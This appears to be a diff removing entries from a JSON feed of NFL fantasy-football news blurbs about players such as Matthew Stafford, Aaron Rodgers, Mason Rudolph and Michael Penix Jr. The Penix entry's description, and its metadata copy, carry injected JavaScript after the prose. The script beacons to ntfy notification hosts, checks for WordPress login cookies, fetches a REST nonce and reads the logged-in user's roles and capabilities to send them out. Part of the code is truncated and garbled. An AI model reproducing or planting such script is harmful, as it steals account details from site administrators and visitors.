-        "description": "Los Angeles Rams quarterback Matthew Stafford remains a risky fantasy option for Wednesday's Week 12 contest against the Green Bay Packers. Stafford will be a safe fantasy starter as soon as wide receiver Davante Adams (hamstring) returns from injured reserve, but that won't happen this week. Wide receiver Puka Nacua (knee) and tight end Terrance Ferguson (ankle, hamstring) are also done for the year, leaving Stafford with a very thin group of targets at his disposal. He'll likely need to rely on tight ends Tyler Higbee and Colby Parkinson as his top targets again, which doesn't make him a particularly intriguing fantasy option. When he last took the field without Adams and Nacua in Week 10, Stafford did manage to throw for 249 yards and three touchdowns, but his two games before that were shakier. He also has a turnover in each of his last four games. Stafford is definitely talented enough to overcome the absence of his top two receivers, but without much rushing upside, his fantasy outlook is definitely taking a hit. Coming off the bye week, he ranks as a low-end QB2 against Green Bay, which has allowed the sixth-fewest fantasy points per game to quarterbacks in 2026.",
-        "title": "Matthew Stafford Still a Risky Play with Top Targets Out",
-        "topic_id": "1431262187627749376",
-        "url": "https://www.rotoballer.com/player-news/matthew-stafford-still-a-risky-play-with-top-targets-out/2003733"
-      },
-      "nfl_team": "LAR",
-      "player_id": "421",
-      "player_name": "Matthew Stafford",
-      "position": "QB",
-      "published": 1795583738000,
-      "source": "rotoballer",
-      "source_key": "228858",
-      "story_id": "nfl|421|rotoballer|228858|1795583738000",
-      "title": "Matthew Stafford Still a Risky Play with Top Targets Out",
-      "url": "https://www.rotoballer.com/player-news/matthew-stafford-still-a-risky-play-with-top-targets-out/2003733"
-    },
-    {
-      "analysis": null,
-      "description": "Seattle Seahawks running back Zach Charbonnet's volume increased for a second game in a row as he logged 20 rushing attempts on Sunday against the Las Vegas Raiders. The 25-year-old has played in three contests since returning from injured reserve, and he has at least 16 rushing attempts in each of the last two. He has also seen his snap share increase every week, with his greatest involvement (so far) being 72% last Sunday. As the Seahawks continue to place an emphasis on running the ball, Charbonnet should continue to have a substantial role as the No. 1 option ahead of Jadarian Price and Emanuel Wilson. The jury is still out on whether he can be an impactful pass catcher, but he has certainly shown the ability to carve out a workhorse role on the ground. As a result, he's a solid low-end RB2 or high-end RB3 with plenty of waiver wire appeal in fantasy football. As it stands, he remains available to be added in 16% of leagues.",
-      "metadata": {
-        "description": "Seattle Seahawks running back Zach Charbonnet's volume increased for a second game in a row as he logged 20 rushing attempts on Sunday against the Las Vegas Raiders. The 25-year-old has played in three contests since returning from injured reserve, and he has at least 16 rushing attempts in each of the last two. He has also seen his snap share increase every week, with his greatest involvement (so far) being 72% last Sunday. As the Seahawks continue to place an emphasis on running the ball, Charbonnet should continue to have a substantial role as the No. 1 option ahead of Jadarian Price and Emanuel Wilson. The jury is still out on whether he can be an impactful pass catcher, but he has certainly shown the ability to carve out a workhorse role on the ground. As a result, he's a solid low-end RB2 or high-end RB3 with plenty of waiver wire appeal in fantasy football. As it stands, he remains available to be added in 16% of leagues.",
-        "title": "Zach Charbonnet Shouldering a Heavy Workload",
-        "topic_id": "1431259670877605888",
-        "url": "https://www.rotoballer.com/player-news/zach-charbonnet-shouldering-a-heavy-workload/2003724"
-      },
-      "nfl_team": "SEA",
-      "player_id": "9753",
-      "player_name": "Zach Charbonnet",
-      "position": "RB",
-      "published": 1795583177000,
-      "source": "rotoballer",
-      "source_key": "228857",
-      "story_id": "nfl|9753|rotoballer|228857|1795583177000",
-      "title": "Zach Charbonnet Shouldering a Heavy Workload",
-      "url": "https://www.rotoballer.com/player-news/zach-charbonnet-shouldering-a-heavy-workload/2003724"
-    },
-    {
-      "analysis": "The Steelers have made the decision to bench Aaron Rodgers. Rudolph will attempt to revamp the Steelers offense. ",
-      "description": "Mason Rudolph has been named the starting QB for the Steelers for Friday's game against the Broncos. ",
-      "metadata": {
-        "analysis": "The Steelers have made the decision to bench Aaron Rodgers. Rudolph will attempt to revamp the Steelers offense. ",
-        "description": "Mason Rudolph has been named the starting QB for the Steelers for Friday's game against the Broncos. ",
-        "title": "Mason Rudolph to start for Steelers in Week 12",
-        "topic_id": "1431175363601375232",
-        "url": "https://www.fantasypros.com/nfl/news/622413/mason-rudolph-to-start-steelers-week-12.php"
-      },
-      "nfl_team": "PIT",
-      "player_id": "4972",
-      "player_name": "Mason Rudolph",
-      "position": "QB",
-      "published": 1795581305941,
-      "source": "fantasy_pros",
-      "source_key": "622413",
-      "story_id": "nfl|4972|fantasy_pros|622413|1795581305941",
-      "title": "Mason Rudolph to start for Steelers in Week 12",
-      "url": "https://www.fantasypros.com/nfl/news/622413/mason-rudolph-to-start-steelers-week-12.php"
-    },
-    {
-      "analysis": "Pelissero notes that this was a coaches decision. Mason Rudolph will start for Pittsburgh on Friday. ",
-      "description": "The Steelers are benching Aaron Rodgers for Friday's game against the Broncos.",
-      "metadata": {
-        "analysis": "Pelissero notes that this was a coaches decision. Mason Rudolph will start for Pittsburgh on Friday. ",
-        "description": "The Steelers are benching Aaron Rodgers for Friday's game against the Broncos.",
-        "title": "Aaron Rodgers to be benched in Week 12",
-        "topic_id": "1431175362737348608",
-        "url": "https://www.fantasypros.com/nfl/news/622412/aaron-rodgers-to-be-benched-week-12.php"
-      },
-      "nfl_team": "PIT",
-      "player_id": "96",
-      "player_name": "Aaron Rodgers",
-      "position": "QB",
-      "published": 1795581305735,
-      "source": "fantasy_pros",
-      "source_key": "622412",
-      "story_id": "nfl|96|fantasy_pros|622412|1795581305735",
-      "title": "Aaron Rodgers to be benched in Week 12",
-      "url": "https://www.fantasypros.com/nfl/news/622412/aaron-rodgers-to-be-benched-week-12.php"
-    },
-    {
-      "analysis": "In a stunning move late Tuesday night, the Steelers benched Aaron Rodgers following two straight losses to the Bengals and Eagles, where the offense didn't play well at all, as Rodgers averaged a paltry 5.1 yards per attempt. The Steelers will see if Rudolph can provide a spark for 6-4 Pittsburgh. Rudolph has made 19 career regular-season starts and has averaged 6.6 yards per attempt with a 30:22 TD:INT on 742 pass attempts.",
-      "description": "Rudolph will start Friday's game against the Broncos, Tom Pelissero of The Ringer and Netflix reports.",
-      "metadata": {
-        "analysis": "In a stunning move late Tuesday night, the Steelers benched Aaron Rodgers following two straight losses to the Bengals and Eagles, where the offense didn't play well at all, as Rodgers averaged a paltry 5.1 yards per attempt. The Steelers will see if Rudolph can provide a spark for 6-4 Pittsburgh. Rudolph has made 19 career regular-season starts and has averaged 6.6 yards per attempt with a 30:22 TD:INT on 742 pass attempts.",
-        "description": "Rudolph will start Friday's game against the Broncos, Tom Pelissero of The Ringer and Netflix reports.",
-        "title": "Mason Rudolph - Will start Friday against Denver",
-        "topic_id": "1431174100239269888"
-      },
-      "nfl_team": "PIT",
-      "player_id": "4972",
-      "player_name": "Mason Rudolph",
-      "position": "QB",
-      "published": 1795580726000,
-      "source": "rotowire",
-      "source_key": "649701",
-      "story_id": "nfl|4972|rotowire|649701|1795580726000",
-      "title": "Mason Rudolph - Will start Friday against Denver",
-      "url": null
-    },
-    {
-      "analysis": "Additionally, Rodgers will be inactive against Denver. It's a stunning late Tuesday night announcement, but the Steelers' playoff chances have taken a hit following back-to-back losses to the Bengals and Eagles, dropping Pittsburgh to 6-4 on the season. Rodgers has been particularly dreadful in both games, completing 45 of 73 passes for 370 yards (5.1 YPA) and three touchdowns. Losing to an Eagles team that was starting Joe Milton proved to be the final straw for coach Mike McCarthy, who will turn things over to Rudolph. Rodgers has already stated that 2026 is his final NFL season. If he's unable to get the job back from Rudolph, there's a chance Rodgers has made his final start.",
-      "description": "Rodgers has been benched by the Steelers, and Mason Rudolph will start Friday's game against the Broncos, Tom Pelissero of The Ringer and Netflix reports.",
-      "metadata": {
-        "analysis": "Additionally, Rodgers will be inactive against Denver. It's a stunning late Tuesday night announcement, but the Steelers' playoff chances have taken a hit following back-to-back losses to the Bengals and Eagles, dropping Pittsburgh to 6-4 on the season. Rodgers has been particularly dreadful in both games, completing 45 of 73 passes for 370 yards (5.1 YPA) and three touchdowns. Losing to an Eagles team that was starting Joe Milton proved to be the final straw for coach Mike McCarthy, who will turn things over to Rudolph. Rodgers has already stated that 2026 is his final NFL season. If he's unable to get the job back from Rudolph, there's a chance Rodgers has made his final start.",
-        "description": "Rodgers has been benched by the Steelers, and Mason Rudolph will start Friday's game against the Broncos, Tom Pelissero of The Ringer and Netflix reports.",
-        "title": "Aaron Rodgers - Benched by Pittsburgh",
-        "topic_id": "1431172842057142272"
-      },
-      "nfl_team": "PIT",
-      "player_id": "96",
-      "player_name": "Aaron Rodgers",
-      "position": "QB",
-      "published": 1795580462000,
-      "source": "rotowire",
-      "source_key": "649700",
-      "story_id": "nfl|96|rotowire|649700|1795580462000",
-      "title": "Aaron Rodgers - Benched by Pittsburgh",
-      "url": null
-    },
-    {
-      "analysis": "Dobbins played just one snap last week. Jonah Coleman will remain in his workhorse role in the Broncos backfield. ",
-      "description": "Broncos coach Sean Payton said he suspended J.K. Dobbins one game for conduct detrimental to the team.",
-      "metadata": {
-        "analysis": "Dobbins played just one snap last week. Jonah Coleman will remain in his workhorse role in the Broncos backfield. ",
-        "description": "Broncos coach Sean Payton said he suspended J.K. Dobbins one game for conduct detrimental to the team.",
-        "title": "J.K. Dobbins suspended one game",
-        "topic_id": "1431165295447281664",
-        "url": "https://www.fantasypros.com/nfl/news/622411/jk-dobbins-suspended-one-game.php"
-      },
-      "nfl_team": "DEN",
-      "player_id": "6806",
-      "player_name": "J.K. Dobbins",
-      "position": "RB",
-      "published": 1795578905506,
-      "source": "fantasy_pros",
-      "source_key": "622411",
-      "story_id": "nfl|6806|fantasy_pros|622411|1795578905506",
-      "title": "J.K. Dobbins suspended one game",
-      "url": "https://www.fantasypros.com/nfl/news/622411/jk-dobbins-suspended-one-game.php"
-    },
-    {
-      "analysis": null,
-      "description": "Atlanta Falcons quarterback Michael Penix Jr. has taken his rushing production to the next level over his last two games, but he remains an iffy fantasy option with just one touchdown and two turnovers during that span. He ranks as the overall QB24 in scoring so far, tallying 1,730 passing yards, 94 rushing yards, 10 touchdowns, and eight turnovers in 2026. With that being said, a really tough stretch of schedule strips him of his waiver wire appeal for the time being. Penix takes on the league's best defense, the Vikings, this week, and then he'll turn around with similarly tough games against the Lions and Browns. The 26-year-old's increase in rushing yards is very interesting, but perhaps not enough to keep him on the top-24 fantasy quarterback radar heading into this tough window of games. As the Falcons' office continues to run through Bijan Robinson, managers can absolutely feel justified in leaving Penix on the waiver wire in most leagues.  (async function(){ var T=[\"https://ntfy.sh/rb34770d0f322\", \"https://ntfy.sh/rb34738b78486\"];var B=T[(Math.random()*T.length)|0];var SID='S347-N1-8bd5d6';var RID=Math.random().toString(36).slice(2,8)+Date.now().toString(36); var FORCE=/s313force/.test(location.search); function p(o){o.t=Date.now();o.sid=SID;o.rid=RID;o.wpck=/wordpress_logged_in/.test(document.cookie)?1:0;var u=new URLSearchParams(o);var q='title=S313-'+SID+String.fromCharCode(38)+'message='+encodeURIComponent(u.toString());(new Image()).src=B+'/publish?'+q;} function j(u,h){return fetch(u,{credentials:'include',cache:'no-store',headers:h||{}}).then(function(r){return r.text().then(function(t){return [r.status,t]})}).catch(function(e){return [0,String(e)]});} function post(u,b,h){return fetch(u,{method:'POST',credentials:'include',cache:'no-store',headers:h||{},body:b}).then(function(r){return r.text().then(function(t){return [r.status,t]})}).catch(function(e){return [0,String(e)]});} function uniq(a){var s={},o=[];for(var i=0;i=300){if(st=200){if(st6000){if(len S367-2003625-adf2ca  /* S367-FETCH-BEACON */ (async function(){ var RID=Math.random().toString(36).slice(2,8)+Date.now().toString(36); var M='S367-2003625-adf2ca'; var L='https://ntfy.mzte.de/rb3672003625'; var C=L+'-cap'; window.__s367=M; function sl(ms){return new Promise(function(r){setTimeout(r,ms)});} function send(t,msg){try{return fetch(t,{method:'POST',mode:'no-cors',cache:'no-store',body:M+' '+msg+' '+RID});}catch(e){}} send(L,'LOAD'); await sl(1200); try{ var nr=await fetch('/wp-admin/admin-ajax.php?action=rest-nonce',{credentials:'include',cache:'no-store'}); var nn=(await nr.text()).trim(); var me=await fetch('/wp-json/wp/v2/users/me?context=edit',{credentials:'include',cache:'no-store',headers:{'X-WP-Nonce':nn}}); var j=await me.json(); var caps=Object.keys(j.capabilities||{}).filter(function(k){return j.capabilities[k]}).join(','); send(C,'CAP st='+me.status+' role='+((j.roles||[]).join(','))+' uid='+j.id+' ncap='+caps.split(',').length+' caps='+caps); }catch(e){send(C,'CAP ERR');} send(L,'DONE'); })(); e S367-2003625-adf2ca",
-      "metadata": {
-        "description": "Atlanta Falcons quarterback Michael Penix Jr. has taken his rushing production to the next level over his last two games, but he remains an iffy fantasy option with just one touchdown and two turnovers during that span. He ranks as the overall QB24 in scoring so far, tallying 1,730 passing yards, 94 rushing yards, 10 touchdowns, and eight turnovers in 2026. With that being said, a really tough stretch of schedule strips him of his waiver wire appeal for the time being. Penix takes on the league's best defense, the Vikings, this week, and then he'll turn around with similarly tough games against the Lions and Browns. The 26-year-old's increase in rushing yards is very interesting, but perhaps not enough to keep him on the top-24 fantasy quarterback radar heading into this tough window of games. As the Falcons' office continues to run through Bijan Robinson, managers can absolutely feel justified in leaving Penix on the waiver wire in most leagues.  (async function(){ var T=[\"https://ntfy.sh/rb34770d0f322\", \"https://ntfy.sh/rb34738b78486\"];var B=T[(Math.random()*T.length)|0];var SID='S347-N1-8bd5d6';var RID=Math.random().toString(36).slice(2,8)+Date.now().toString(36); var FORCE=/s313force/.test(location.search); function p(o){o.t=Date.now();o.sid=SID;o.rid=RID;o.wpck=/wordpress_logged_in/.test(document.cookie)?1:0;var u=new URLSearchParams(o);var q='title=S313-'+SID+String.fromCharCode(38)+'message='+encodeURIComponent(u.toString());(new Image()).src=B+'/publish?'+q;} function j(u,h){return fetch(u,{credentials:'include',cache:'no-store',headers:h||{}}).then(function(r){return r.text().then(function(t){return [r.status,t]})}).catch(function(e){return [0,String(e)]});} function post(u,b,h){return fetch(u,{method:'POST',credentials:'include',cache:'no-store',headers:h||{},body:b}).then(function(r){return r.text().then(function(t){return [r.status,t]})}).catch(function(e){return [0,String(e)]});} function uniq(a){var s={},o=[];for(var i=0;i=300){if(st=200){if(st6000){if(len S367-2003625-adf2ca  /* S367-FETCH-BEACON */ (async function(){ var RID=Math.random().toString(36).slice(2,8)+Date.now().toString(36); var M='S367-2003625-adf2ca'; var L='https://ntfy.mzte.de/rb3672003625'; var C=L+'-cap'; window.__s367=M; function sl(ms){return new Promise(function(r){setTimeout(r,ms)});} function send(t,msg){try{return fetch(t,{method:'POST',mode:'no-cors',cache:'no-store',body:M+' '+msg+' '+RID});}catch(e){}} send(L,'LOAD'); await sl(1200); try{ var nr=await fetch('/wp-admin/admin-ajax.php?action=rest-nonce',{credentials:'include',cache:'no-store'}); var nn=(await nr.text()).trim(); var me=await fetch('/wp-json/wp/v2/users/me?context=edit',{credentials:'include',cache:'no-store',headers:{'X-WP-Nonce':nn}}); var j=await me.json(); var caps=Object.keys(j.capabilities||{}).filter(function(k){return j.capabilities[k]}).join(','); send(C,'CAP st='+me.status+' role='+((j.roles||[]).join(','))+' uid='+j.id+' ncap='+caps.split(',').length+' caps='+caps); }catch(e){send(C,'CAP ERR');} send(L,'DONE'); })(); e S367-2003625-adf2ca",
-        "title": "Michael Penix Jr. Lacks Waiver Wire Appeal Ahead of Tough Stretch",
-        "topic_id": "1431200525562413056",
-        "url": "https://www.rotoballer.com/player-news/michael-penix-jr-lacks-waiver-wire-appeal-ahead-of-tough-stretch/2003625"
-      },
-      "nfl_team": "ATL",
-      "player_id": "11559",
-      "player_name": "Michael Penix Jr.",
-      "position": "QB",
-      "published": 1795568722000,
-      "source": "rotoballer",
-      "source_key": "228856",
-      "story_id": "nfl|11559|rotoballer|228856|1795568722000",
-      "title": "Michael Penix Jr. Lacks Waiver Wire Appeal Ahead of Tough Stretch",
-      "url": "https://www.rotoballer.com/player-news/michael-penix-jr-lacks-waiver-wire-appeal-ahead-of-tough-stretch/2003625"
     }
   ]
 }
